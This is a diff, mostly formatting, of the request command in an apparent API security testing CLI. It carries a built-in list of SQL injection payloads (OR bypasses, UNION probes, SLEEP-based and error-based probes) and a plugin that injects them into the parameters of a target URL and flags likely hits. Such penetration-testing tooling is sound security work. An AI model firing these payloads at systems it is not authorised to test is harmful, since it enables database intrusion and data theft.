@@ -31,56 +31,87 @@ logger = get_logger(__name__)
 # ---------------------------------------------------------------------------
 # ANSI colour constants
 # ---------------------------------------------------------------------------
-_RESET   = "\033[0m"
-_BOLD    = "\033[1m"
-_CYAN    = "\033[96m"
-_GREEN   = "\033[92m"
-_YELLOW  = "\033[93m"
-_RED     = "\033[91m"
-_GRAY    = "\033[90m"
+_RESET = "\033[0m"
+_BOLD = "\033[1m"
+_CYAN = "\033[96m"
+_GREEN = "\033[92m"
+_YELLOW = "\033[93m"
+_RED = "\033[91m"
+_GRAY = "\033[90m"
 _MAGENTA = "\033[95m"
-_BLUE    = "\033[94m"
-_WHITE   = "\033[97m"
+_BLUE = "\033[94m"
+_WHITE = "\033[97m"
 
 # ---------------------------------------------------------------------------
 # Default keywords to highlight in response bodies (security-relevant fields)
 # Colour: bold magenta -- not configurable by the user, just the keyword list.
 # ---------------------------------------------------------------------------
-DEFAULT_HIGHLIGHT_KEYWORDS: frozenset[str] = frozenset({
-    "token", "access_token", "refresh_token", "id_token", "auth_token",
-    "password", "passwd", "pass", "secret", "api_key", "apikey", "api_secret",
-    "mfa", "otp", "totp", "code", "auth", "session", "session_id",
-    "bearer", "jwt", "credential", "credentials", "key", "private_key",
-    "client_secret", "client_id", "private", "hash", "salt", "pin",
-})
+DEFAULT_HIGHLIGHT_KEYWORDS: frozenset[str] = frozenset(
+    {
+        "token",
+        "access_token",
+        "refresh_token",
+        "id_token",
+        "auth_token",
+        "password",
+        "passwd",
+        "pass",
+        "secret",
+        "api_key",
+        "apikey",
+        "api_secret",
+        "mfa",
+        "otp",
+        "totp",
+        "code",
+        "auth",
+        "session",
+        "session_id",
+        "bearer",
+        "jwt",
+        "credential",
+        "credentials",
+        "key",
+        "private_key",
+        "client_secret",
+        "client_id",
+        "private",
+        "hash",
+        "salt",
+        "pin",
+    }
+)
 
 # ---------------------------------------------------------------------------
 # SQL injection plugin -- payloads and error indicators
 # ---------------------------------------------------------------------------
 SQLI_PAYLOADS: list[dict[str, str]] = [
     # Basic OR bypass
-    {"payload": "' OR '1'='1",                 "label": "OR true (single quote)"},
-    {"payload": "' OR '1'='1'--",              "label": "OR true + comment"},
-    {"payload": "' OR 1=1--",                  "label": "OR 1=1 comment"},
-    {"payload": "\" OR \"1\"=\"1",             "label": "OR true (double quote)"},
-    {"payload": "' OR 1=1#",                   "label": "OR 1=1 hash comment"},
-    {"payload": "1 OR 1=1",                    "label": "numeric OR bypass"},
+    {"payload": "' OR '1'='1", "label": "OR true (single quote)"},
+    {"payload": "' OR '1'='1'--", "label": "OR true + comment"},
+    {"payload": "' OR 1=1--", "label": "OR 1=1 comment"},
+    {"payload": '" OR "1"="1', "label": "OR true (double quote)"},
+    {"payload": "' OR 1=1#", "label": "OR 1=1 hash comment"},
+    {"payload": "1 OR 1=1", "label": "numeric OR bypass"},
     # Admin bypass
-    {"payload": "admin'--",                    "label": "admin comment bypass"},
-    {"payload": "' OR 1=1 LIMIT 1--",          "label": "OR limit 1"},
+    {"payload": "admin'--", "label": "admin comment bypass"},
+    {"payload": "' OR 1=1 LIMIT 1--", "label": "OR limit 1"},
     # UNION probes
-    {"payload": "' UNION SELECT NULL--",       "label": "UNION 1 col"},
-    {"payload": "' UNION SELECT NULL,NULL--",  "label": "UNION 2 cols"},
+    {"payload": "' UNION SELECT NULL--", "label": "UNION 1 col"},
+    {"payload": "' UNION SELECT NULL,NULL--", "label": "UNION 2 cols"},
     {"payload": "' UNION SELECT NULL,NULL,NULL--", "label": "UNION 3 cols"},
     # Blind time-based (MySQL)
-    {"payload": "' AND SLEEP(2)--",            "label": "MySQL SLEEP(2)"},
+    {"payload": "' AND SLEEP(2)--", "label": "MySQL SLEEP(2)"},
     {"payload": "1; SELECT IF(1=1,SLEEP(2),0)--", "label": "MySQL IF SLEEP"},
     # Blind boolean
-    {"payload": "' AND 1=1--",                 "label": "blind AND true"},
-    {"payload": "' AND 1=2--",                 "label": "blind AND false"},
+    {"payload": "' AND 1=1--", "label": "blind AND true"},
+    {"payload": "' AND 1=2--", "label": "blind AND false"},
     # Error-based
     {"payload": "' AND EXTRACTVALUE(1,CONCAT(0x7e,version()))--", "label": "MySQL extractvalue"},
-    {"payload": "' AND (SELECT 1 FROM(SELECT COUNT(*),CONCAT(version(),0x3a,FLOOR(RAND(0)*2))x FROM information_schema.tables GROUP BY x)a)--", "label": "MySQL GROUP BY error"},
+    {
+        "payload": "' AND (SELECT 1 FROM(SELECT COUNT(*),CONCAT(version(),0x3a,FLOOR(RAND(0)*2))x FROM information_schema.tables GROUP BY x)a)--",
+        "label": "MySQL GROUP BY error",
+    },
 ]
 
 # Patterns in response that indicate SQLi hit
@@ -106,6 +137,7 @@ SQLI_ERROR_PATTERNS: list[re.Pattern[str]] = [
 # ---------------------------------------------------------------------------
 # Helpers
 # ---------------------------------------------------------------------------
+
 
 def _status_color(code: int) -> str:
     if 200 <= code < 300:
@@ -134,8 +166,7 @@ def _parse_fields(fields: tuple[str, ...]) -> dict[str, Any]:
             result[key.strip()] = value
         else:
             raise click.BadParameter(
-                f"Invalid field {field!r}. "
-                "Use key=value (string) or key:=rawjson (typed value).",
+                f"Invalid field {field!r}. Use key=value (string) or key:=rawjson (typed value).",
                 param_hint="FIELDS",
             )
     return result
@@ -168,7 +199,7 @@ def _highlight_keywords(text: str, keywords: frozenset[str]) -> str:
         # Uses word-boundary-like anchor with quote chars to avoid partial matches.
         result = re.sub(
             rf'("{re.escape(kw)}")(\s*:)',
-            lambda m: f'{_BOLD}{_MAGENTA}{m.group(1)}{_RESET}{m.group(2)}',
+            lambda m: f"{_BOLD}{_MAGENTA}{m.group(1)}{_RESET}{m.group(2)}",
             result,
             flags=re.IGNORECASE,
         )
@@ -178,6 +209,7 @@ def _highlight_keywords(text: str, keywords: frozenset[str]) -> str:
 # ---------------------------------------------------------------------------
 # Coloured request/response dump
 # ---------------------------------------------------------------------------
+
 
 def _print_request_dump(
     *,
@@ -193,7 +225,7 @@ def _print_request_dump(
     highlight_keywords: frozenset[str] = DEFAULT_HIGHLIGHT_KEYWORDS,
 ) -> None:
     """Print a coloured request/response dump to stdout."""
-    sep  = "─" * 60
+    sep = "─" * 60
     wide = "═" * 60
 
     # ── REQUEST ──────────────────────────────────────────────────────────
@@ -252,7 +284,7 @@ def _print_request_dump(
     click.echo()
     MAX_BODY = 8192
     body_to_show = resp_body[:MAX_BODY] if resp_body else ""
-    truncated    = len(resp_body or "") > MAX_BODY
+    truncated = len(resp_body or "") > MAX_BODY
 
     is_json = "json" in content_type.lower()
     if not is_json and body_to_show and body_to_show.strip().startswith(("{", "[")):
@@ -291,14 +323,14 @@ def _print_scan_results(secrets: list, url: str, method: str) -> None:
             f"redacted: {_YELLOW}{s.redacted}{_RESET}"
         )
     click.echo(
-        f"\n{_YELLOW}⚠  Sensitive data detected. "
-        f"Review the endpoint's access controls.{_RESET}\n"
+        f"\n{_YELLOW}⚠  Sensitive data detected. Review the endpoint's access controls.{_RESET}\n"
     )
 
 
 # ---------------------------------------------------------------------------
 # Async request execution
 # ---------------------------------------------------------------------------
+
 
 async def _execute_request(
     method: str,
@@ -319,8 +351,8 @@ async def _execute_request(
     from utils.http_client import HTTPRequestEngine, RateLimiter, RetryConfig
 
     rate_limiter = RateLimiter(RateLimitConfig(requests_per_second=1000, burst_size=1000))
-    retry_cfg    = RetryConfig(max_attempts=1)
-    eff_verify   = False if proxy else verify_ssl
+    retry_cfg = RetryConfig(max_attempts=1)
+    eff_verify = False if proxy else verify_ssl
 
     engine = HTTPRequestEngine(
         rate_limiter=rate_limiter,
@@ -364,17 +396,20 @@ async def _execute_request(
 # SQL injection plugin
 # ---------------------------------------------------------------------------
 
-def _inject_param(url: str, params: dict[str, str], param_name: str, value: str) -> tuple[str, dict[str, str]]:
+
+def _inject_param(
+    url: str, params: dict[str, str], param_name: str, value: str
+) -> tuple[str, dict[str, str]]:
     """Return (new_url, new_params_dict) with param_name replaced by value.
 
     Handles parameters both in the URL query string and in the explicit
     params dict so either source works correctly.
     """
-    parsed    = urlparse(url)
+    parsed = urlparse(url)
     qs_params = parse_qs(parsed.query, keep_blank_values=True)
 
     new_params = dict(params)
-    new_qs     = {k: v for k, v in qs_params.items()}
+    new_qs = dict(qs_params)
 
     if param_name in new_qs:
         new_qs[param_name] = [value]
@@ -389,7 +424,7 @@ def _inject_param(url: str, params: dict[str, str], param_name: str, value: str)
     # Parameter not found in either location -- add to query string
     new_qs[param_name] = [value]
     new_query = urlencode({k: v[0] for k, v in new_qs.items()})
-    new_url   = urlunparse(parsed._replace(query=new_query))
+    new_url = urlunparse(parsed._replace(query=new_query))
     return new_url, new_params
 
 
@@ -449,10 +484,12 @@ def _load_payloads_from_file(path: str) -> list[dict[str, str]]:
             if isinstance(item, str):
                 result.append({"payload": item, "label": f"custom-{i + 1}"})
             elif isinstance(item, dict) and "payload" in item:
-                result.append({
-                    "payload": str(item["payload"]),
-                    "label": str(item.get("label", f"custom-{i + 1}")),
-                })
+                result.append(
+                    {
+                        "payload": str(item["payload"]),
+                        "label": str(item.get("label", f"custom-{i + 1}")),
+                    }
+                )
             else:
                 raise click.BadParameter(
                     f"Payload file {path!r}: item {i} must be a string or "
@@ -524,7 +561,7 @@ async def _run_sqli_plugin(
     for param in parameters:
         for entry in active_payloads:
             payload = entry["payload"]
-            label   = entry["label"]
+            label = entry["label"]
 
             inj_url, inj_params = _inject_param(url, params, param, payload)
 
@@ -555,31 +592,36 @@ async def _run_sqli_plugin(
                 continue
 
             resp_status = result["status_code"]
-            resp_body   = result["response_body"]
-            resp_len    = len(resp_body)
-            len_diff    = resp_len - baseline_length
+            resp_body = result["response_body"]
+            resp_len = len(resp_body)
+            len_diff = resp_len - baseline_length
             status_diff = resp_status != baseline_status
 
             # Determine if this looks like a hit
             error_patterns = _check_sqli_indicators(resp_body)
-            len_anomaly    = abs(len_diff) > 50  # response size changed significantly
+            len_anomaly = abs(len_diff) > 50  # response size changed significantly
             status_anomaly = status_diff
 
             is_hit = bool(error_patterns) or (len_anomaly and resp_status < 500)
-            is_possible = not is_hit and len_anomaly
+            # A status-code change vs. baseline (e.g. 200 -> 500 from a malformed
+            # SQL query) is a soft injection signal: surface it as "possible"
+            # without promoting it to a strong hit on its own.
+            is_possible = not is_hit and (len_anomaly or status_anomaly)
 
             if is_hit:
                 result_label = f"{_BOLD}{_RED}POSSIBLE HIT ⚠{_RESET}"
-                findings.append({
-                    "param": param,
-                    "payload": payload,
-                    "label": label,
-                    "status": resp_status,
-                    "length": resp_len,
-                    "diff": len_diff,
-                    "indicators": error_patterns,
-                    "body_snippet": resp_body[:300],
-                })
+                findings.append(
+                    {
+                        "param": param,
+                        "payload": payload,
+                        "label": label,
+                        "status": resp_status,
+                        "length": resp_len,
+                        "diff": len_diff,
+                        "indicators": error_patterns,
+                        "body_snippet": resp_body[:300],
+                    }
+                )
             elif is_possible:
                 result_label = f"{_YELLOW}ANOMALY{_RESET}"
             else:
@@ -605,23 +647,32 @@ async def _run_sqli_plugin(
     # Summary
     click.echo(f"\n{_BOLD}{'─' * 60}{_RESET}")
     if findings:
-        click.echo(f"\n{_BOLD}{_RED}  ⚠  {len(findings)} potential SQLi finding(s) detected:{_RESET}\n")
+        click.echo(
+            f"\n{_BOLD}{_RED}  ⚠  {len(findings)} potential SQLi finding(s) detected:{_RESET}\n"
+        )
         for i, f in enumerate(findings, 1):
             click.echo(f"  {_BOLD}[{i}]{_RESET} Parameter: {_MAGENTA}{f['param']}{_RESET}")
             click.echo(f"      Payload:   {f['payload']}")
-            click.echo(f"      Status:    {f['status']}  |  Length: {f['length']}  |  Diff: {f['diff']:+d}")
+            click.echo(
+                f"      Status:    {f['status']}  |  Length: {f['length']}  |  Diff: {f['diff']:+d}"
+            )
             if f["indicators"]:
                 click.echo(f"      Errors:    {_RED}{'; '.join(f['indicators'][:2])}{_RESET}")
-            click.echo(f"      Snippet:   {_GRAY}{f['body_snippet'][:120].replace(chr(10), ' ')}{_RESET}")
+            click.echo(
+                f"      Snippet:   {_GRAY}{f['body_snippet'][:120].replace(chr(10), ' ')}{_RESET}"
+            )
             click.echo()
     else:
         click.echo(f"\n{_GREEN}  [✓] No obvious SQL injection indicators detected.{_RESET}")
-        click.echo(f"      {_GRAY}(Manual review recommended for blind injection scenarios){_RESET}\n")
+        click.echo(
+            f"      {_GRAY}(Manual review recommended for blind injection scenarios){_RESET}\n"
+        )
 
 
 # ---------------------------------------------------------------------------
 # Session persistence
 # ---------------------------------------------------------------------------
+
 
 def _save_to_session(result: dict[str, Any], path: str) -> None:
     session_path = Path(path)
@@ -633,24 +684,28 @@ def _save_to_session(result: dict[str, Any], path: str) -> None:
     else:
         session = {"findings": []}
 
-    session.setdefault("findings", []).append({
-        "id": f"req-{len(session['findings']) + 1}",
-        "scan_id": "manual_request",
-        "category": "MANUAL_REQUEST",
-        "severity": "INFO",
-        "endpoint": result["url"],
-        "method": result["method"],
-        "status_code": result["status_code"],
-        "response_size": len(result["response_body"] or ""),
-        "response_time": result["elapsed"],
-        "evidence": f"Manual {result['method']} request, status {result['status_code']}",
-        "recommendation": "",
-        "payload": json.dumps(result.get("request_body")) if result.get("request_body") else None,
-        "metadata": {
-            "headers": result["request_headers"],
-            "response_headers": result["response_headers"],
-        },
-    })
+    session.setdefault("findings", []).append(
+        {
+            "id": f"req-{len(session['findings']) + 1}",
+            "scan_id": "manual_request",
+            "category": "MANUAL_REQUEST",
+            "severity": "INFO",
+            "endpoint": result["url"],
+            "method": result["method"],
+            "status_code": result["status_code"],
+            "response_size": len(result["response_body"] or ""),
+            "response_time": result["elapsed"],
+            "evidence": f"Manual {result['method']} request, status {result['status_code']}",
+            "recommendation": "",
+            "payload": json.dumps(result.get("request_body"))
+            if result.get("request_body")
+            else None,
+            "metadata": {
+                "headers": result["request_headers"],
+                "response_headers": result["response_headers"],
+            },
+        }
+    )
 
     session_path.parent.mkdir(parents=True, exist_ok=True)
     session_path.write_text(json.dumps(session, indent=2, ensure_ascii=False), encoding="utf-8")
@@ -662,7 +717,15 @@ def _save_to_session(result: dict[str, Any], path: str) -> None:
 # ---------------------------------------------------------------------------
 
 KNOWN_METHODS = {
-    "GET", "POST", "PUT", "PATCH", "DELETE", "HEAD", "OPTIONS", "TRACE", "CONNECT",
+    "GET",
+    "POST",
+    "PUT",
+    "PATCH",
+    "DELETE",
+    "HEAD",
+    "OPTIONS",
+    "TRACE",
+    "CONNECT",
 }
 
 SUPPORTED_PLUGINS = {"sqlinjection"}
@@ -673,75 +736,144 @@ SUPPORTED_PLUGINS = {"sqlinjection"}
 @click.argument("url")
 @click.argument("fields", nargs=-1, metavar="[KEY=VALUE ...]")
 # ── Body ──────────────────────────────────────────────────────────────────
-@click.option("--json", "json_str", default=None, metavar="JSON",
-              help="Request body as a JSON string. Sets Content-Type: application/json.")
-@click.option("--form", "-F", "form_pairs", multiple=True, metavar="KEY=VALUE",
-              help="Form field (repeatable). Sets Content-Type: application/x-www-form-urlencoded.")
-@click.option("--raw", "raw_body", default=None, metavar="TEXT",
-              help="Raw request body string.")
+@click.option(
+    "--json",
+    "json_str",
+    default=None,
+    metavar="JSON",
+    help="Request body as a JSON string. Sets Content-Type: application/json.",
+)
+@click.option(
+    "--form",
+    "-F",
+    "form_pairs",
+    multiple=True,
+    metavar="KEY=VALUE",
+    help="Form field (repeatable). Sets Content-Type: application/x-www-form-urlencoded.",
+)
+@click.option("--raw", "raw_body", default=None, metavar="TEXT", help="Raw request body string.")
 # ── Auth / headers ────────────────────────────────────────────────────────
-@click.option("--header", "-H", "raw_headers", multiple=True, metavar="Name: Value",
-              help="Extra request header (repeatable).")
-@click.option("--jwt", "jwt_token", default=None, metavar="TOKEN",
-              help="JWT/Bearer token -> Authorization: Bearer <token>.")
+@click.option(
+    "--header",
+    "-H",
+    "raw_headers",
+    multiple=True,
+    metavar="Name: Value",
+    help="Extra request header (repeatable).",
+)
+@click.option(
+    "--jwt",
+    "jwt_token",
+    default=None,
+    metavar="TOKEN",
+    help="JWT/Bearer token -> Authorization: Bearer <token>.",
+)
 # ── Routing ───────────────────────────────────────────────────────────────
-@click.option("--proxy", default=None, metavar="URL",
-              help=(
-                  "Intercepting proxy (Burp/Caido/Hetty/mitmproxy).\n"
-                  "HTTP: --proxy http://127.0.0.1:8080\n"
-                  "SOCKS5: --proxy socks5://127.0.0.1:9050\n"
-                  "TLS verification is disabled automatically."
-              ))
-@click.option("--param", "-p", "raw_params", multiple=True, metavar="KEY=VALUE",
-              help="Query-string parameter (repeatable).")
-@click.option("--follow-redirects", is_flag=True, default=False,
-              help="Follow HTTP 3xx redirects.")
-@click.option("--no-verify", is_flag=True, default=False,
-              help="Disable TLS certificate verification.")
-@click.option("--timeout", type=float, default=30.0, show_default=True, metavar="SECS",
-              help="Per-request timeout in seconds.")
+@click.option(
+    "--proxy",
+    default=None,
+    metavar="URL",
+    help=(
+        "Intercepting proxy (Burp/Caido/Hetty/mitmproxy).\n"
+        "HTTP: --proxy http://127.0.0.1:8080\n"
+        "SOCKS5: --proxy socks5://127.0.0.1:9050\n"
+        "TLS verification is disabled automatically."
+    ),
+)
+@click.option(
+    "--param",
+    "-p",
+    "raw_params",
+    multiple=True,
+    metavar="KEY=VALUE",
+    help="Query-string parameter (repeatable).",
+)
+@click.option("--follow-redirects", is_flag=True, default=False, help="Follow HTTP 3xx redirects.")
+@click.option(
+    "--no-verify", is_flag=True, default=False, help="Disable TLS certificate verification."
+)
+@click.option(
+    "--timeout",
+    type=float,
+    default=30.0,
+    show_default=True,
+    metavar="SECS",
+    help="Per-request timeout in seconds.",
+)
 # ── Output ────────────────────────────────────────────────────────────────
-@click.option("--quiet", "-q", is_flag=True, default=False,
-              help="Print only the response body (for piping).")
-@click.option("--output", "-o",
-              type=click.Choice(["text", "json"], case_sensitive=False),
-              default="text", show_default=True,
-              help="'text' -- coloured dump (default). 'json' -- machine-readable.")
-@click.option("--highlight", "extra_highlights", multiple=True, metavar="WORD",
-              help=(
-                  "Extra keyword to highlight in the response body (repeatable). "
-                  "Default keywords: token, password, mfa, code, secret, key, jwt, ..."
-              ))
-@click.option("--scan-response", is_flag=True, default=False,
-              help="Scan response for leaked credentials/secrets.")
-@click.option("--save-session", "save_session", default=None,
-              type=click.Path(dir_okay=False, writable=True), metavar="FILE",
-              help="Append to a replay session file (compatible with 'apileaks replay').")
-@click.option("--fail-on-error", is_flag=True, default=False,
-              help="Exit 1 on HTTP 4xx or 5xx response.")
+@click.option(
+    "--quiet", "-q", is_flag=True, default=False, help="Print only the response body (for piping)."
+)
+@click.option(
+    "--output",
+    "-o",
+    type=click.Choice(["text", "json"], case_sensitive=False),
+    default="text",
+    show_default=True,
+    help="'text' -- coloured dump (default). 'json' -- machine-readable.",
+)
+@click.option(
+    "--highlight",
+    "extra_highlights",
+    multiple=True,
+    metavar="WORD",
+    help=(
+        "Extra keyword to highlight in the response body (repeatable). "
+        "Default keywords: token, password, mfa, code, secret, key, jwt, ..."
+    ),
+)
+@click.option(
+    "--scan-response",
+    is_flag=True,
+    default=False,
+    help="Scan response for leaked credentials/secrets.",
+)
+@click.option(
+    "--save-session",
+    "save_session",
+    default=None,
+    type=click.Path(dir_okay=False, writable=True),
+    metavar="FILE",
+    help="Append to a replay session file (compatible with 'apileaks replay').",
+)
+@click.option(
+    "--fail-on-error", is_flag=True, default=False, help="Exit 1 on HTTP 4xx or 5xx response."
+)
 # ── Plugins ───────────────────────────────────────────────────────────────
-@click.option("--plugin", "plugin_name", default=None, metavar="NAME",
-              type=click.Choice(["sqlinjection"], case_sensitive=False),
-              help=(
-                  "Run a named testing plugin after the initial request.\n"
-                  "Available: sqlinjection"
-              ))
-@click.option("--parameters", "plugin_params", default=None, metavar="PARAM[,PARAM]",
-              help=(
-                  "Comma-separated list of parameters to target with --plugin.\n"
-                  "Example: --plugin sqlinjection --parameters token,id,username"
-              ))
-@click.option("--payload-file", "payload_file", default=None,
-              type=click.Path(exists=True, dir_okay=False, readable=True), metavar="FILE",
-              help=(
-                  "Load payloads from a file instead of the built-in list.\n"
-                  "Formats supported:\n"
-                  "  plain text  -- one payload per line, # = comment\n"
-                  '  JSON array  -- ["payload1", "payload2"]\n'
-                  '  JSON objs   -- [{"payload":"...", "label":"..."}]\n'
-                  "When provided, replaces (not extends) the default payloads.\n"
-                  "Example: --plugin sqlinjection --parameters token --payload-file sqli.txt"
-              ))
+@click.option(
+    "--plugin",
+    "plugin_name",
+    default=None,
+    metavar="NAME",
+    type=click.Choice(["sqlinjection"], case_sensitive=False),
+    help=("Run a named testing plugin after the initial request.\nAvailable: sqlinjection"),
+)
+@click.option(
+    "--parameters",
+    "plugin_params",
+    default=None,
+    metavar="PARAM[,PARAM]",
+    help=(
+        "Comma-separated list of parameters to target with --plugin.\n"
+        "Example: --plugin sqlinjection --parameters token,id,username"
+    ),
+)
+@click.option(
+    "--payload-file",
+    "payload_file",
+    default=None,
+    type=click.Path(exists=True, dir_okay=False, readable=True),
+    metavar="FILE",
+    help=(
+        "Load payloads from a file instead of the built-in list.\n"
+        "Formats supported:\n"
+        "  plain text  -- one payload per line, # = comment\n"
+        '  JSON array  -- ["payload1", "payload2"]\n'
+        '  JSON objs   -- [{"payload":"...", "label":"..."}]\n'
+        "When provided, replaces (not extends) the default payloads.\n"
+        "Example: --plugin sqlinjection --parameters token --payload-file sqli.txt"
+    ),
+)
 @click.pass_context
 def request_cmd(
     ctx,
@@ -834,7 +966,9 @@ def request_cmd(
         try:
             json_body = json.loads(json_str)
         except json.JSONDecodeError as exc:
-            raise click.BadParameter(f"--json is not valid JSON: {exc}", param_hint="--json") from exc
+            raise click.BadParameter(
+                f"--json is not valid JSON: {exc}", param_hint="--json"
+            ) from exc
         extra_headers.setdefault("Content-Type", "application/json")
     elif fields:
         json_body = _parse_fields(fields)
@@ -854,7 +988,8 @@ def request_cmd(
     try:
         result = asyncio.run(
             _execute_request(
-                method, url,
+                method,
+                url,
                 headers=extra_headers,
                 json_body=json_body,
                 form_data=form_data,
@@ -893,6 +1028,7 @@ def request_cmd(
         }
         if scan_response:
             from utils.secret_scanner import scan_for_secrets
+
             secrets = scan_for_secrets(
                 body=result["response_body"],
                 headers=result["response_headers"],
@@ -900,8 +1036,7 @@ def request_cmd(
                 method=method,
             )
             output_data["secrets_found"] = [
-                {"pattern": s.pattern_name, "redacted": s.redacted}
-                for s in secrets
+                {"pattern": s.pattern_name, "redacted": s.redacted} for s in secrets
             ]
         click.echo(json.dumps(output_data, indent=2, ensure_ascii=False))
 
@@ -920,6 +1055,7 @@ def request_cmd(
         )
         if scan_response:
             from utils.secret_scanner import scan_for_secrets
+
             secrets = scan_for_secrets(
                 body=result["response_body"],
                 headers=result["response_headers"],
